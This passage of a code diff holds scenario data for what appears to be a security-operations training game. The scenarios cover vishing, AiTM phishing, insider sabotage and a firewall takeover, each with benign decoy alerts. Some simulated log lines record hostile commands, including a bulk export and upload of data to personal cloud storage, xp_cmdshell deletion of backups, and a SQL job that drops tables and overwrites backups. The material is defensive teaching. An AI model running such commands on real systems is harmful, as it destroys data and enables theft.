+     req:['key:cert-7F3A','host:WS-HR-05'],adds:['user:adm.kowalski'],
+     ev:[[0,'Win 4768',R`host=DC-01 account=adm.kowalski pre-auth=PKINIT cert_serial=cert-7F3A cert_template=HRUserAuth client=10.20.10.5`,1]],
+     hint:'Compare it with his real smart-card logon from PAW-03.',
+     explain:'Real attack. The attacker is now domain admin. Revoke the certificate and disable adm.kowalski (and tell him in the morning).'},
+    {id:'n7c5',t:198,stage:'Persistence',sev:'Critical',src:'Identity',title:'New account added to Domain Admins',
+     desc:'An unknown account was created and added to Domain Admins.',
+     req:['user:adm.kowalski'],adds:['user:svc_update'],
+     ev:[[0,'Win 4720',R`host=DC-01 subject=adm.kowalski created=svc_update src=10.20.10.5`,1],[0.3,'Win 4728',R`host=DC-01 member=svc_update group="Domain Admins" by=adm.kowalski`,1]],
+     hint:'Backup admins are a sign of a confident attacker.',
+     explain:'Real attack. A second admin account, so that disabling one isn\u2019t enough. Disable svc_update too.'},
+    {id:'n7c6',t:250,stage:'Domain compromise (DCSync)',sev:'Critical',src:'Identity',title:'DCSync from the HR workstation',fatal:true,
+     desc:'Directory replication was requested from a non-DC.',
+     req:[['user:adm.kowalski','user:svc_update']],adds:[],
+     ev:[[0,'Win 4662',R`host=DC-01 subject=svc_update right=DS-Replication-Get-Changes-All src=10.20.10.5`,1]],
+     hint:'Too late.',
+     explain:'Every hash in the domain is gone.',
+     lose:'A forgotten certificate template turned an HR laptop into domain admin. Every password hash in HARBORLINE has been replicated out.'}
+   ]}
+ ]
+},
+/* --------------------------------- NIGHT 8 --------------------------------- */
+{
+ id:'n8', num:8, week:2, name:'Help Desk',
+ tag:'"Hi, it\u2019s Priya. New phone, can you reset my MFA?" She\u2019s on vacation in Japan.',
+ based:'Help-desk social engineering in the style of Scattered Spider: vishing for an MFA reset, adding a rogue federated identity provider for persistence, then cloud data theft and extortion.',
+ brief:'Tonight\u2019s attacker has no exploit, just a phone. The helpdesk runs overnight, and your cloud platform lead is on PTO in Japan.',
+ intel:[
+  'Help-desk vishing is hitting the transport sector. Attackers pose as admins, armed with HR data from LinkedIn and old breaches.',
+  'Policy: MFA resets for privileged accounts need a video call with the employee\u2019s manager.',
+  'A rogue federated IdP lets an attacker mint tokens for anyone. Suspend it, as well as disabling users.'
+ ],
+ ents:{
+  'user:t.nguyen':['Tran Nguyen · IT Helpdesk (overnight)',40],
+  'user:p.okoro':['Priya Okoro · Cloud platform lead · Global Administrator · on PTO (Japan)',80],
+  'user:b.lowe':['Bea Lowe · Sales',40],
+  'host:WS-HD-02':['Helpdesk workstation · t.nguyen · 10.20.11.2',50],
+  'vendor:harb0rline-sso':['Federated identity provider · issuer https://sts.harb0rline-sso.com · added tonight',0],
+  'vendor:AWS-SSO':['AWS IAM Identity Center federation for harborline-prod',300],
+  'key:AKIABKPADMIN':['Access key for IAM user backup-admin · AdministratorAccess · created tonight',0],
+  'ip:172.58.94.20':['External · residential proxy network · Texas, US',0],
+  'ip:126.75.12.40':['External · mobile ISP · Tokyo, JP',40]
+ },
+ alias:{'10.20.11.2':'host:WS-HD-02'},
+ bg:[
+  [0.5,'HR',R`p.okoro out of office (PTO, Japan) until Nov 28. Backup: g.adeyemi.`],
+  [1,'Policy',R`Privileged MFA reset requires a video call with the employee and their manager. Knowledge-based questions alone are NOT sufficient.`],
+  [2,'ITSM',R`CHG-2620: Terraform adds role analytics-ro in harborline-prod tonight.`],
+  [3,'AWS',R`scheduled S3 replication job "dr-nightly" (us-east-1 → us-west-2) runs 03:00.`],
+  [18,'Telephony',R`inbound helpdesk call caller_id="+1 910-555-0182" claimed=p.okoro duration=6m agent=t.nguyen`]
+ ],
+ noise:[
+  {id:'n8a',t:30,sev:'Medium',src:'Identity',title:'Helpdesk password reset for a sales user',
+   desc:'An overnight password and MFA reset.',
+   ev:[[30,'Entra ID',R`audit action="reset password + MFA" target=b.lowe by=t.nguyen ref=REQ-8960 verification="video call with manager J. Holt"`,1]],
+   hint:'What verification was used?',
+   explain:'False positive. A video call with the manager, as policy requires. Compare it with how p.okoro\u2019s reset was verified.'},
+  {id:'n8b',t:72,sev:'Medium',src:'Identity',title:'Repeated MFA failures: p.okoro from Tokyo',
+   desc:'Several failed MFA attempts from a Japanese mobile IP.',
+   ev:[[72,'Entra ID',R`signin user=p.okoro result=failure reason="MFA method not registered on this device" ip=126.75.12.40 loc=Tokyo,JP device=compliant (her phone)`,1]],
+   hint:'If this is the real Priya, why is her MFA failing?',
+   explain:'False positive as an alert: this is the real p.okoro, on her real phone in Tokyo. But it\u2019s a huge clue. Her MFA was reset by someone else tonight, so she\u2019s locked out while the impostor is in.'},
+  {id:'n8c',t:122,sev:'Medium',src:'Cloud',title:'New IAM role created in production',
+   desc:'A role was created in the production AWS account.',
+   ev:[[122,'CloudTrail',R`api=iam:CreateRole role=analytics-ro actor=role/terraform-ci ref=CHG-2620`,1]],
+   hint:'Ticket?',
+   explain:'False positive. Terraform, as scheduled (CHG-2620).'},
+  {id:'n8d',t:181,sev:'Medium',src:'Cloud',title:'Large S3 data transfer',
+   desc:'Hundreds of GB copied between buckets.',
+   ev:[[181,'CloudTrail',R`s3 replication job=dr-nightly src=hl-shipments (us-east-1) dst=hl-shipments-dr (us-west-2) bytes=410GB actor=service:s3-replication`,1]],
+   hint:'Where is it going, and who is moving it?',
+   explain:'False positive. It\u2019s the nightly DR replication into your own bucket, run by the S3 service.'}
+ ],
+ chains:[
+  {name:'Main intrusion: vishing → cloud extortion', main:true, delay:{ent:'ip:172.58.94.20',mins:30},
+   steps:[
+    {id:'n8c1',t:20,stage:'Initial access (help-desk vishing)',sev:'Medium',src:'Identity',title:'Helpdesk reset MFA for a Global Administrator',
+     desc:'MFA methods were removed for a privileged account after a phone call.',
+     req:[],adds:['user:p.okoro'],
+     ev:[[0,'Entra ID',R`audit action="reset MFA methods" target=p.okoro (Global Administrator) by=t.nguyen ref=REQ-8961 verification="employee ID + last 4 of SSN"`,1]],
+     hint:'Where is p.okoro this week, and what does the policy require?',
+     explain:'Real attack. She\u2019s on PTO in Japan, the verification used knowable data, and policy requires a video call. Disable p.okoro (revoke sessions) and talk to the helpdesk.'},
+    {id:'n8c2',t:44,stage:'Account takeover',sev:'High',src:'Identity',title:'Global Admin signed in from a residential proxy with new MFA',
+     desc:'A new authenticator was registered and used immediately from an unmanaged device.',
+     req:['user:p.okoro'],adds:['ip:172.58.94.20'],
+     ev:[[0,'Entra ID',R`audit action="register authenticator" user=p.okoro device="iPhone (unregistered)" ip=172.58.94.20`,1],
+         [0.5,'Entra ID',R`signin user=p.okoro result=success ip=172.58.94.20 loc=Texas,US device=unmanaged`,1]],
+     hint:'Texas and Tokyo, at the same time?',
+     explain:'Real attack. The impostor is in. Disable the account and block the proxy IP.'},
+    {id:'n8c3',t:88,stage:'Persistence (rogue IdP)',sev:'Critical',src:'Identity',title:'Global Admin added a federated identity provider',
+     desc:'A new federation was configured that trusts an external token issuer.',
+     req:['user:p.okoro'],adds:['vendor:harb0rline-sso'],
+     ev:[[0,'Entra ID',R`audit action="Set domain authentication" domain=harborline.com federation=added idp=harb0rline-sso issuer=https://sts.harb0rline-sso.com by=p.okoro`,1]],
+     hint:'Look closely at the issuer\u2019s spelling.',
+     explain:'Real attack. With a rogue IdP, the attacker can mint tokens for any user, even after p.okoro is disabled. Suspend harb0rline-sso.'},
+    {id:'n8c4',t:138,stage:'Cloud privilege',sev:'High',src:'Cloud',title:'New IAM user with AdministratorAccess and an access key',
+     desc:'Through SSO, someone created a long-lived admin user in production.',
+     req:[['user:p.okoro','vendor:harb0rline-sso']],adds:['key:AKIABKPADMIN'],
+     ev:[[0,'CloudTrail',R`api=iam:CreateUser user=backup-admin actor=AWS-SSO/p.okoro src=172.58.94.20`,1],[0.4,'CloudTrail',R`api=iam:CreateAccessKey key=AKIABKPADMIN policy=AdministratorAccess`,1]],
+     hint:'Long-lived keys survive identity cleanup.',
+     explain:'Real attack. A third way back in. Revoke AKIABKPADMIN.'},
+    {id:'n8c5',t:192,stage:'Exfiltration',sev:'Critical',src:'Cloud',title:'Bulk S3 download to an external host',
+     desc:'1.2 TB downloaded from the shipments bucket with the new key.',
+     req:['key:AKIABKPADMIN'],adds:[],
+     ev:[[0,'CloudTrail',R`s3:GetObject bucket=hl-shipments key=AKIABKPADMIN src=172.58.94.20 objects=2.1M bytes=1.2TB`,1]],
+     hint:'Compare it with dr-nightly.',
+     explain:'Real attack. The data is leaving to an external IP, not to your own DR bucket. Revoke the key.'},
+    {id:'n8c6',t:246,stage:'Extortion',sev:'Critical',src:'Cloud',title:'Bucket contents deleted, ransom note uploaded',fatal:true,
+     desc:'Versioning was disabled, objects were deleted, and README_PAY.txt was uploaded.',
+     req:['key:AKIABKPADMIN'],adds:[],
+     ev:[[0,'CloudTrail',R`s3:PutBucketVersioning=Suspended; DeleteObjects count=2.1M; PutObject README_PAY.txt key=AKIABKPADMIN`,1]],
+     hint:'Too late.',
+     explain:'Extortion. It started with a six-minute phone call.',
+     lose:'Your shipment history is deleted, a ransom note sits in the bucket, and a leak-site countdown has started. The whole thing began with a six-minute phone call to the helpdesk.'}
+   ]}
+ ]
+},
+/* --------------------------------- NIGHT 9 --------------------------------- */
+{
+ id:'n9', num:9, week:2, name:'Middleman',
+ tag:'MFA was satisfied. The attacker was standing between the user and the login page.',
+ based:'Adversary-in-the-middle phishing kits that proxy the real Microsoft login and steal the session cookie, so MFA is "passed", then reuse the account to phish colleagues internally.',
+ brief:'Customs filings are due at 06:00, so the customs team is working late. The security awareness team also has a phishing simulation running tonight, which is going to make your queue confusing.',
+ intel:[
+  'AiTM phishing proxies the real login page. MFA succeeds, and the session cookie is stolen.',
+  'Disable the account to revoke its sessions. Resetting the password alone does not kill stolen cookies.',
+  'Tonight: the PhishSim awareness campaign runs, and HR announces a new benefits portal (benefitsharbor.com).'
+ ],
+ ents:{
+  'user:r.diaz':['Rosa Diaz · Customs liaison',40],
+  'user:o.grant':['Owen Grant · VP Sales · approves large customer refunds',60],
+  'user:h.stone':['Helen Stone · HR Director',40],
+  'host:WS-CUS-03':['Workstation · Customs · r.diaz · 10.20.12.3',50],
+  'domain:harborline-login.com':['Domain registered 2 days ago · TLS certificate issued yesterday',0],
+  'domain:benefitsharbor.com':['HR benefits portal vendor (contracted)',80],
+  'domain:phishsim.io':['Security awareness simulation platform (contracted)',60],
+  'ip:45.95.169.12':['External · VPS · phishing proxy',0],
+  'ip:103.21.58.7':['External · mobile ISP · Singapore',40]
+ },
+ alias:{'10.20.12.3':'host:WS-CUS-03'},
+ bg:[
+  [0.5,'ITSM',R`SEC-AW-12: PhishSim campaign "Payroll Update" runs tonight. Landing domain phishsim.io. Clicks are expected and tracked.`],
+  [1,'HR',R`h.stone announcing the new benefits portal at 02:00: benefitsharbor.com (vendor contract HR-V-77).`],
+  [1.5,'ITSM',R`Travel: o.grant in Singapore Nov 18–25.`],
+  [12,'Email',R`inbound to=r.diaz from="Harborline IT" <it-support@harb0rline.co> subject="Password expires today - keep current password" link=https://harborline-login.com/common/oauth2`]
+ ],
+ noise:[
+  {id:'n9a',t:26,sev:'Medium',src:'Proxy',title:'Users clicked links to an unknown domain',
+   desc:'Eleven users clicked the same link within 10 minutes.',
+   ev:[[26,'Proxy',R`GET https://phishsim.io/l/payroll-update clicks=11 users=various category=Security Awareness`,1]],
+   hint:'Search ITSM for that domain.',
+   explain:'False positive. It\u2019s tonight\u2019s sanctioned awareness campaign (SEC-AW-12).'},
+  {id:'n9b',t:68,sev:'Medium',src:'Cloud',title:'Mass SharePoint download by a sales VP',
+   desc:'600 files downloaded from the Sales site.',
+   ev:[[68,'SharePoint',R`download user=o.grant site=/sites/Sales files=600 ip=103.21.58.7 loc=Singapore device=compliant`,1]],
+   hint:'Where is o.grant this week, and on what device?',
+   explain:'False positive. He\u2019s in Singapore during his working day, on a compliant device, syncing for customer meetings. Compare it with tonight\u2019s other bulk download.'},
+  {id:'n9c',t:118,sev:'Medium',src:'Cloud',title:'External sharing link created',
+   desc:'A customs folder was shared with a guest account.',
+   ev:[[118,'SharePoint',R`share by=r.diaz folder=/Customs/Filings-Nov guest=broker@coastalcustoms.com type=specific-people expiry=7d created_at=21:02 (scheduled, applied by policy)`,1]],
+   hint:'Specific person, expiry, known broker?',
+   explain:'False positive. Rosa set this share up at 21:02, before she was phished, for the customs broker the team uses every month. It\u2019s one named guest with a 7-day expiry. The attacker\u2019s activity tonight is the scripted bulk download, not this.'},
+  {id:'n9d',t:182,sev:'Medium',src:'Email',title:'Email with a link to an unfamiliar domain sent to 300 users',
+   desc:'An internal mass email linking to an external portal.',
+   ev:[[182,'Exchange',R`send from=h.stone to=all-staff subject="Open enrollment: new benefits portal" link=https://benefitsharbor.com client=Outlook desktop`,1]],
+   hint:'Compare it with tonight\u2019s other internal mass email. Sender, client, domain.',
+   explain:'False positive. HR\u2019s announced portal, sent from Outlook desktop by the HR director, to a contracted vendor domain.'}
+ ],
+ chains:[
+  {name:'Main intrusion: AiTM phish → internal spread → payment fraud', main:true, delay:{ent:'domain:harborline-login.com',mins:30},
+   steps:[
+    {id:'n9c1',t:14,stage:'Initial access (AiTM)',sev:'Medium',src:'Identity',title:'Sign-in "from" a VPS right after a visit to a lookalike domain',
+     desc:'r.diaz browsed to a 2-day-old login lookalike. Seconds later her account signed in, with MFA satisfied, from a VPS.',
+     req:[],adds:['user:r.diaz','domain:harborline-login.com','ip:45.95.169.12'],
+     ev:[[-0.5,'Proxy',R`host=WS-CUS-03 user=r.diaz GET https://harborline-login.com/common/oauth2/authorize cert_age=1d category=Uncategorized`,1],
+         [0,'Entra ID',R`signin user=r.diaz result=success mfa=satisfied (push) ip=45.95.169.12 ua="Mozilla/5.0 … Chrome/131"`,1]],
+     hint:'MFA succeeded. From where?',
+     explain:'Real attack. AiTM: the phishing site relayed her real login and took the session cookie. Disable r.diaz to revoke the sessions, and block the domain.'},
+    {id:'n9c2',t:40,stage:'Session hijack',sev:'High',src:'Identity',title:'Same session token replayed from a different IP and browser',
+     desc:'r.diaz\u2019s session is being used from a second location with a different user agent.',
+     req:['user:r.diaz'],adds:[],
+     ev:[[0,'Entra ID',R`token_replay user=r.diaz session=same ip=45.95.169.12 ua="python-httpx/0.27" app=SharePoint`,1]],
+     hint:'People don\u2019t browse SharePoint with python-httpx.',
+     explain:'Real attack. A stolen cookie is in use. Disable the account.'},
+    {id:'n9c3',t:92,stage:'Collection',sev:'High',src:'Cloud',title:'2,900 customs documents downloaded through the hijacked session',
+     desc:'A bulk download from the Customs site using the replayed token.',
+     req:['user:r.diaz'],adds:[],
+     ev:[[0,'SharePoint',R`download user=r.diaz site=/sites/Customs files=2,900 ip=45.95.169.12 ua=python-httpx`,1]],
+     hint:'Compare it with o.grant\u2019s download.',
+     explain:'Real attack. A scripted bulk download from a VPS. Customs data is worth a lot for cargo theft.'},
+    {id:'n9c4',t:146,stage:'Internal phishing',sev:'High',src:'Email',title:'Internal email from r.diaz to 240 colleagues with a login link',
+     desc:'A "shared document" email was sent from r.diaz\u2019s real mailbox to most of the company.',
+     req:['user:r.diaz'],adds:['user:o.grant'],
+     ev:[[0,'Exchange',R`send from=r.diaz to=240 internal subject="Customs filing - please review & sign" link=https://harborline-login.com/docs client=REST API ip=45.95.169.12`,1],
+         [6,'Entra ID',R`signin user=o.grant result=success mfa=satisfied ip=45.95.169.12`]],
+     hint:'Compare it with h.stone\u2019s email. Client and link.',
+     explain:'Real attack. Internal phishing from a trusted sender. Check who clicked: o.grant\u2019s account now signs in from the phishing proxy too. Disable o.grant.'},
+    {id:'n9c5',t:196,stage:'Fraud setup',sev:'High',src:'ERP',title:'VP Sales approved an unusual customer refund',
+     desc:'A $1.9M "overpayment refund" to a new bank account was approved from o.grant\u2019s session.',
+     req:['user:o.grant'],adds:[],
+     ev:[[0,'ERP',R`refund_request=RF-2290 customer="Pacific Reefer Lines" amount=$1,900,000 new_bank=yes approved_by=o.grant ip=45.95.169.12`,1]],
+     hint:'Where is the approval coming from?',
+     explain:'Real attack. The approval came from the phishing proxy, not from Singapore. Disable o.grant before treasury releases it.'},
+    {id:'n9c6',t:250,stage:'Theft',sev:'Critical',src:'ERP',title:'Refund released: $1.9M',fatal:true,
+     desc:'Treasury\u2019s overnight batch paid the approved refund.',
+     req:['user:o.grant'],adds:[],
+     ev:[[0,'ERP',R`batch released RF-2290 $1,900,000`,1]],
+     hint:'Too late.',
+     explain:'The refund was paid.',
+     lose:'$1.9M was released as a "refund". MFA was satisfied at every single step, because the attacker stood in the middle of every login.'}
+   ]}
+ ]
+},
+/* --------------------------------- NIGHT 10 --------------------------------- */
+{
+ id:'n10', num:10, week:2, name:'Two Weeks\u2019 Notice',
+ tag:'The DBA resigned on Monday. Tonight he\u2019s working late.',
+ based:'Insider data theft and sabotage by departing employees, including the late-2025 Coupang breach traced to a former employee and the insider arrests in the Desjardins case.',
+ brief:'Week 2 ends with someone who already has the keys. d.kerr, a senior DBA, handed in his notice and leaves Dec 4. HR flagged him for watchlist monitoring. Insider cases are delicate: be right, and be proportionate.',
+ intel:[
+  'HR watchlist: d.kerr (Senior DBA), resignation effective Dec 4. Access stays until then by policy.',
+  'Tonight: l.fong runs month-end reporting and is on call for SQL patching (CHG-2640).',
+  'The nightly SQL Agent job IndexMaint runs at 03:30. It\u2019s normal.'
+ ],
+ ents:{
+  'user:d.kerr':['Dylan Kerr · Senior DBA · resigned (leaves Dec 4) · HR watchlist',60],
+  'user:l.fong':['Lena Fong · DBA team lead · on call',60],
+  'user:svc_sql':['Service account · SQL Server + SQL Agent jobs on SQL-01',200],
+  'user:r.hale':['Robin Hale · IT Ops',40],
+  'host:SQL-01':['SQL server · ERP database · 10.20.2.20',300],
+  'host:WS-DBA-01':['Workstation · DBA team · d.kerr · 10.20.13.1',50],
+  'host:WS-DBA-02':['Workstation · DBA team · l.fong · 10.20.13.2',50],
+  'domain:filebox.cloud':['Personal cloud storage (consumer)',30]
+ },
+ alias:{'10.20.2.20':'host:SQL-01','10.20.13.1':'host:WS-DBA-01','10.20.13.2':'host:WS-DBA-02'},
+ bg:[
+  [0.5,'HR',R`watchlist: d.kerr (Senior DBA) resignation effective Dec 4. Monitor, don\u2019t restrict, unless there\u2019s evidence of misuse.`],
+  [1,'ITSM',R`CHG-2640: SQL cumulative update on SQL-01 02:00–03:00, l.fong on call.`],
+  [1.5,'ITSM',R`REQ-9001 l.fong: month-end margin report (customer_contracts, carrier_rates).`],
+  [2,'SQL Agent',R`job IndexMaint owner=svc_sql schedule=daily 03:30 (since 2021)`],
+  [10,'Win 4624',R`host=WS-DBA-01 type=10 (RDP from home VPN) account=HARBORLINE\d.kerr`]
+ ],
+ noise:[
+  {id:'n10a',t:36,sev:'Medium',src:'Database',title:'Large query against customer contract tables',
+   desc:'A DBA read 1.8M rows from sensitive commercial tables.',
+   ev:[[36,'SQL audit',R`host=SQL-01 login=l.fong client=WS-DBA-02 query="SELECT … FROM customer_contracts JOIN carrier_rates …" rows=1.8M ref=REQ-9001`,1]],
+   hint:'Who, from where, and is there a ticket?',
+   explain:'False positive. l.fong\u2019s ticketed month-end report. Compare it with the other DBA\u2019s query.'},
+  {id:'n10b',t:126,sev:'Medium',src:'Identity',title:'Privileged sign-in to the SQL server at night',
+   desc:'A DBA logged in to SQL-01 at 01:00.',
+   ev:[[126,'Win 4624',R`host=SQL-01 type=10 account=HARBORLINE\l.fong src=10.20.13.2 ref=CHG-2640`,1]],
+   hint:'On call?',
+   explain:'False positive. The on-call DBA starting her patch window.'},
+  {id:'n10c',t:160,sev:'Medium',src:'EDR',title:'USB mass storage device connected',
+   desc:'A removable drive was mounted on an IT machine.',
+   ev:[[160,'EDR',R`usb_mount host=WS-IT-07 user=r.hale device="Kingston DT 64GB" label=WIN11_IMG files_written=0`,1]],
+   hint:'What\u2019s on the drive, and was anything written to it?',
+   explain:'False positive. IT\u2019s imaging drive. Nothing was written to it.'},
+  {id:'n10d',t:272,sev:'Low',src:'Database',title:'SQL Agent job executed at night',
+   desc:'A scheduled maintenance job ran.',
+   ev:[[272,'SQL Agent',R`job IndexMaint owner=svc_sql steps=rebuild_indexes,update_stats result=success duration=11m`,1]],
+   hint:'Compare it with the other job created tonight.',
+   explain:'False positive. The real nightly IndexMaint, unchanged since 2021.'}
+ ],
+ chains:[
+  {name:'Main incident: departing DBA → theft → sabotage', main:true,
+   steps:[
+    {id:'n10c1',t:22,stage:'Unusual access',sev:'Medium',src:'Database',title:'Watchlisted DBA dumped commercial tables he doesn\u2019t normally touch',
+     desc:'SELECT * on pricing and contract tables, 2.1M rows, outside any ticket.',
+     req:[],adds:['user:d.kerr','host:WS-DBA-01'],
+     ev:[[0,'SQL audit',R`host=SQL-01 login=d.kerr client=WS-DBA-01 query="SELECT * FROM customer_contracts; SELECT * FROM carrier_rates" rows=2.1M ticket=none`,1]],
+     hint:'Compare it with l.fong\u2019s query. Ticket? Scope?',
+     explain:'Real incident. It\u2019s not his normal work, there\u2019s no ticket, and he\u2019s on the watchlist. Alone it might be curiosity. Keep watching: the next step decides it.'},
+    {id:'n10c2',t:70,stage:'Staging',sev:'Medium',src:'Database',title:'Database export written to local disk',
+     desc:'bcp exported the same tables to the DBA workstation.',
+     req:['user:d.kerr'],adds:[],
+     ev:[[0,'Sysmon 1',R`host=WS-DBA-01 user=d.kerr image=bcp.exe cmd="bcp customer_contracts out C:\temp\cc.dat -S SQL-01 -T"`,1],
+         [1,'Sysmon 11',R`host=WS-DBA-01 file=C:\temp\export_1120.7z size=3.4GB`,1]],
+     hint:'Why compress a pricing table?',
+     explain:'Real incident. He\u2019s staging data to take it. This is enough to act: disable d.kerr and isolate WS-DBA-01.'},
+    {id:'n10c3',t:118,stage:'Exfiltration',sev:'High',src:'Proxy',title:'3.4 GB upload to personal cloud storage',
+     desc:'The archive went to a consumer file-sharing service.',
+     req:['host:WS-DBA-01'],adds:['domain:filebox.cloud'],
+     ev:[[0,'Proxy',R`host=WS-DBA-01 user=d.kerr POST https://filebox.cloud/upload bytes_out=3.4GB file=export_1120.7z`,1]],
+     hint:'Block the domain and isolate the host.',
+     explain:'Real incident. Customer pricing is leaving for a competitor. Isolate the host and block the domain.'},
+    {id:'n10c4',t:168,stage:'Sabotage setup',sev:'High',src:'Database',title:'New SQL Agent job created to run as the SQL service account',
+     desc:'d.kerr created a job named like the real maintenance job, scheduled for 04:30.',
+     req:['user:d.kerr'],adds:['user:svc_sql'],
+     ev:[[0,'SQL Agent',R`job_create name=IndexMaint_v2 owner=svc_sql created_by=d.kerr schedule=once 04:30 step="DROP TABLE … ; BACKUP … WITH FORMAT TO NUL"`,1]],
+     hint:'Read the job step, then compare it with the real IndexMaint.',
+     explain:'Real incident: a logic bomb. It drops ERP tables and overwrites the backups. Disable svc_sql (the job runs as it) or isolate SQL-01, and disable d.kerr.'},
+    {id:'n10c5',t:212,stage:'Destroying recovery',sev:'Critical',src:'Database',title:'Backup history deleted on SQL-01',
+     desc:'msdb backup history and the most recent backup files were removed.',
+     req:[['user:d.kerr','user:svc_sql']],adds:[],
+     ev:[[0,'SQL audit',R`host=SQL-01 login=d.kerr exec sp_delete_backuphistory @oldest_date='2026-11-21'; xp_cmdshell 'del \\BKP-01\sql\ERP_*.bak'`,1]],
+     hint:'Last warning.',
+     explain:'Real incident. Recovery is being destroyed before the bomb goes off.'},
+    {id:'n10c6',t:330,stage:'Sabotage',sev:'Critical',src:'Database',title:'IndexMaint_v2 executed: ERP tables dropped',fatal:true,
+     desc:'The rogue job ran.',
+     req:['user:svc_sql'],adds:[],
+     ev:[[0,'SQL Agent',R`job IndexMaint_v2 run_as=svc_sql result=success tables_dropped=212`,1]],
+     hint:'Too late.',
+     explain:'The ERP is gone.',
+     lose:'At 04:30 the rogue job dropped 212 ERP tables, and the backups were already gone. Harborline can\u2019t invoice or dispatch, and its pricing is sitting in a personal cloud drive.'}
+   ]}
+ ]
+},
+/* =============================== WEEK 3 · IRON & WIRE =============================== */
+/* --------------------------------- NIGHT 11 --------------------------------- */
+{
+ id:'n11', num:11, week:3, name:'Edge Case',
+ tag:'The firewall is supposed to keep them out. Tonight it\u2019s taking orders from them.',
+ based:'Firewall management-interface authentication bypasses exploited in 2025, where attackers created rogue local admins, added firewall rules and stole configs, as part of the wider campaign against edge devices.',
+ brief:'Week 3 goes after the metal: firewalls, hypervisors, servers nobody remembers. Tonight\u2019s target is the perimeter firewall itself. Its management interface was left reachable from the internet after a vendor install last month.',
+ intel:[
+  'Firewall management interfaces exposed to the internet are being hit with an auth bypass. Look for rogue local admins.',
+  'Tonight: a.morgan adds a partner SFTP rule (CHG-2701), and HA failover testing runs at 03:00.',
+  'Containing the firewall itself would take the whole company offline. Find a smaller move.'
+ ],
+ ents:{
+  'host:FW-01':['Perimeter firewall · HA primary · 10.10.0.1',800],
+  'vendor:FW-WAN-MGMT':['Firewall management interface reachable from the internet (WAN) · disabling it is safe',0],
+  'user:fw_support':['Local firewall admin · created tonight',0],
+  'user:a.morgan':['Alex Morgan · Network engineer',40],
+  'rule:rule-9001':['Firewall rule 9001 · WAN → RDS-01:3389 · created tonight',0],
+  'rule:rule-8820':['Firewall rule 8820 · partner SFTP 198.51.100.24 → SFTP-01:22 · CHG-2701',120],
+  'host:RDS-01':['Remote Desktop server · dispatch apps · 10.20.14.1',150],
+  'host:SFTP-01':['Partner SFTP server · DMZ · 10.10.5.4',100],
+  'user:w.chang':['Wes Chang · Dispatcher',40],
+  'user:svc_deploy':['Service account · software deployment · local admin on all servers',200],
+  'ip:185.174.137.9':['External · VPS · no history',0],
+  'ip:198.51.100.24':['External · Coastal Customs (partner, fixed IP)',80]
+ },
+ alias:{'10.10.0.1':'host:FW-01','10.20.14.1':'host:RDS-01','10.10.5.4':'host:SFTP-01'},
+ bg:[
+  [0.5,'ITSM',R`CHG-2701 approved: a.morgan adds firewall rule for partner SFTP (Coastal Customs, 198.51.100.24 → SFTP-01).`],
+  [1,'ITSM',R`CHG-2705: firewall HA failover test 03:00–03:10.`],
+  [1.5,'Audit',R`finding AUD-77: FW-01 management interface reachable from WAN since vendor install (Oct 14). Remediation pending.`],
+  [6,'IPS',R`background internet scanning blocked: 12,400 events/hour (normal)`]
+ ],
+ noise:[
+  {id:'n11a',t:26,sev:'Medium',src:'Firewall',title:'Administrator login to the firewall',
+   desc:'A named admin logged in to FW-01 management.',
+   ev:[[26,'FW-01',R`admin login user=a.morgan src=10.20.3.40 (mgmt VLAN) method=sso+mfa ref=CHG-2701`,1]],
+   hint:'Source interface and method.',
+   explain:'False positive. A named engineer on the internal management VLAN with SSO and MFA, under a change ticket.'},
+  {id:'n11b',t:64,sev:'Medium',src:'Firewall',title:'New inbound firewall rule',
+   desc:'An inbound allow rule was added at night.',
+   ev:[[64,'FW-01',R`policy add id=rule-8820 from=198.51.100.24 to=SFTP-01:22 by=a.morgan ref=CHG-2701`,1]],
+   hint:'Compare it with the other new rule tonight: source, destination, author.',
+   explain:'False positive. It\u2019s scoped to one partner IP and one port on a DMZ server, by a named admin with a ticket.'},
+  {id:'n11c',t:120,sev:'Low',src:'IPS',title:'Port scan from the internet',
+   desc:'An external host scanned 1,000 ports on the public range.',
+   ev:[[120,'IPS',R`scan src=162.142.125.0/24 (Censys) ports=1000 action=blocked`,1]],
+   hint:'Background radiation.',
+   explain:'False positive. It\u2019s an internet survey scanner, and it was blocked.'},
+  {id:'n11d',t:241,sev:'Medium',src:'Firewall',title:'Firewall HA failover',
+   desc:'The firewall pair switched active members.',
+   ev:[[241,'FW-01',R`ha event: primary → secondary (manual) ref=CHG-2705, back to primary 03:08`,1]],
+   hint:'Ticket?',
+   explain:'False positive. The scheduled failover test.'}
+ ],
+ chains:[
+  {name:'Main intrusion: firewall takeover → ransomware', main:true, delay:{ent:'ip:185.174.137.9',mins:30},
+   steps:[
+    {id:'n11c1',t:16,stage:'Initial access (edge auth bypass)',sev:'High',src:'Firewall',title:'Firewall admin session from the internet without a login',
+     desc:'An admin websocket session opened on the WAN interface with no successful authentication event.',
+     req:[],adds:['vendor:FW-WAN-MGMT','ip:185.174.137.9'],
+     ev:[[0,'FW-01',R`mgmt websocket /ws/cli session=super_admin src=185.174.137.9 interface=wan (FW-WAN-MGMT) auth_event=none`,1]],
+     hint:'Read audit finding AUD-77.',
+     explain:'Real attack. An auth bypass on the exposed management interface. Don\u2019t isolate the firewall: turn off WAN management (suspend FW-WAN-MGMT) and block the IP.'},
+    {id:'n11c2',t:46,stage:'Persistence (rogue admin)',sev:'High',src:'Firewall',title:'New local admin account on the firewall',
+     desc:'A local super-admin was created from the WAN session.',
+     req:['vendor:FW-WAN-MGMT'],adds:['user:fw_support'],
+     ev:[[0,'FW-01',R`config user add name=fw_support profile=super_admin by=wan-session src=185.174.137.9`,1]],
+     hint:'Nobody creates "support" admins at midnight.',
+     explain:'Real attack. A backdoor admin so the attacker keeps access after the bug is closed. Disable fw_support.'},
+    {id:'n11c3',t:88,stage:'Credential access',sev:'High',src:'Firewall',title:'Full firewall configuration downloaded',
+     desc:'The complete config backup, including VPN user hashes and LDAP credentials, was exported.',
+     req:[['vendor:FW-WAN-MGMT','user:fw_support']],adds:[],
+     ev:[[0,'FW-01',R`config backup full=yes include_secrets=yes by=fw_support src=185.174.137.9`,1]],
+     hint:'What\u2019s in a full config backup?',
+     explain:'Real attack. Every secret on the firewall is now offline-crackable.'},
+    {id:'n11c4',t:134,stage:'Opening a door',sev:'High',src:'Firewall',title:'New rule: internet → RDS-01 RDP, any source',
+     desc:'An inbound rule exposes the remote desktop server to the whole internet.',
+     req:[['vendor:FW-WAN-MGMT','user:fw_support']],adds:['rule:rule-9001'],
